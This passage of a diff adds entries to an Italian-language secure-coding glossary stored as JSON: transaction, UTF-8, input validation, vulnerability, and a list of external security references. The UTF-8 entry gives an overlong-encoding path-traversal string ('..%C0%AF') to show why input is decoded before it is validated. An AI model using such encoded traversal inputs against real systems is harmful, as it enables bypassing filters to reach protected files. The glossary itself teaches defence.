+     "html": "<p>Un&rsquo;operazione di business con conseguenze reali, come un pagamento, un trasferimento o un ordine. Nei database la parola indica anche un gruppo di istruzioni che hanno tutte successo o falliscono tutte insieme.</p><div class=\"ex\"><span class=\"exl\">Esempio</span><pre><code>Business:  trasferimento di 500 EUR dal conto A al conto B\nDatabase:  BEGIN; UPDATE acct SET bal=bal-500 WHERE id=A;\n           UPDATE acct SET bal=bal+500 WHERE id=B; COMMIT;</code></pre>Le transazioni di alto valore meritano controlli pi&ugrave; forti: riautenticazione, autenticazione a pi&ugrave; fattori (MFA), token per richiesta e limiti al numero di transazioni eseguibili per periodo.</div>",
+     "match": [
+      "transazion[ei]",
+      "transazionale",
+      "transazionali"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "utf-8",
+     "name": "UTF-8",
+     "html": "<p>Una codifica a lunghezza variabile di Unicode, retrocompatibile con ASCII e normalmente scelta per ogni input e output di un&rsquo;applicazione moderna.</p><div class=\"ex\"><span class=\"exl\">Esempio</span>Alcuni decodificatori in passato accettavano sequenze \"overlong\": <code>%C0%AF</code> viene decodificato come <code>/</code> ma non &egrave; UTF-8 valido. Un filtro che bloccava <code>../</code> prima della decodifica lasciava passare <code>..%C0%AF</code> &mdash; da qui: prima decodificare, poi validare.</div>",
+     "match": [
+      "UTF-8"
+     ],
+     "extended": true
+    },
+    {
+     "slug": "input-validation",
+     "name": "Validazione dell'input",
+     "html": "<p>Un insieme di controlli che verificano che le proprietà di tutti i dati di input corrispondano a quanto atteso dall'applicazione, inclusi tipi, lunghezze, intervalli, set di caratteri accettabili, e che non includano caratteri pericolosi noti.</p>",
+     "match": [
+      "validazion[ei] dell'input",
+      "validazion[ei] degli input",
+      "validazion[ei] dei dati di input",
+      "validazion[ei] dei dati in input",
+      "validar[ei] (?:l'|gli )?input",
+      "input validation"
+     ]
+    },
+    {
+     "slug": "vulnerability",
+     "name": "Vulnerabilità",
+     "html": "<p>Una debolezza che rende il sistema suscettibile ad attacchi o danni.</p>",
+     "match": [
+      "vulnerabilità"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "appendix-c",
+   "letter": "C",
+   "nav": "Riferimenti esterni",
+   "title": "Appendice C: Riferimenti esterni",
+   "kind": "html",
+   "html": "<h3 id=\"cited-references\">Riferimenti citati</h3> <ul> <li>SANS CIS Controls versione 8</li> </ul> <blockquote> <p><a href=\"https://www.sans.org/blog/cis-controls-v8/\">https://www.sans.org/blog/cis-controls-v8/</a></p> </blockquote> <ul> <li>Web Application Security Consortium</li> </ul> <blockquote> <p><a href=\"http://www.webappsec.org/\">http://www.webappsec.org/</a></p> </blockquote> <ul> <li>Common Weakness Enumeration (CWE)</li> </ul> <blockquote> <p><a href=\"https://cwe.mitre.org/\">https://cwe.mitre.org/</a></p> </blockquote> <ul> <li>CERT Secure Coding</li> </ul> <blockquote> <p><a href=\"http://www.cert.org/secure-coding/\">http://www.cert.org/secure-coding/</a></p> </blockquote> <ul> <li>MSDN Security Developer Center</li> </ul> <blockquote> <p><a href=\"http://msdn.microsoft.com/en-us/security/default.aspx\">http://msdn.microsoft.com/en-us/security/default.aspx</a></p> </blockquote> <h3 id=\"security-advisory-sites\">Siti di security advisory</h3> <p>Risorse utili per verificare la presenza di vulnerabilità note nell'infrastruttura di supporto e nei framework</p> <blockquote> <p>Secunia Citrix Vulnerability List:</p> </blockquote> <ul> <li><a href=\"https://www.flexera.com/products/software-vulnerability-research/secunia-research\">https://www.flexera.com/products/software-vulnerability-research/secunia-research</a></li> </ul> <blockquote> <p>Common Vulnerability Enumeration:</p> </blockquote> <ul> <li><a href=\"https://www.cve.org/\">https://www.cve.org/</a></li> </ul>"
+  }
+ ]
+}
